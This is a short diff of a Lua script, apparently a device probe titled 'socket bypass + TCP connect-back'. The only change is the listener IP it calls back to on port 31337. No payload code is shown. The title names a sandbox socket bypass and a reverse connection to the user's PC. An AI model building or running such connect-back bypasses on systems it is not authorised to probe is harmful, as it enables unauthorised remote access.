@@ -9,7 +9,7 @@
 --
 -- BEFORE SENDING: Set PC_IP below to your PC's LAN IP address.
 
-local PC_IP = "203.0.113.11"    -- *** CHANGE THIS TO YOUR PC's IP ***
+local PC_IP = "203.0.113.13"    -- *** CHANGE THIS TO YOUR PC's IP ***
 local PC_PORT = 31337
 
 print("=== PROBE 46c: SOCKET BYPASS + TCP CONNECT-BACK ===")
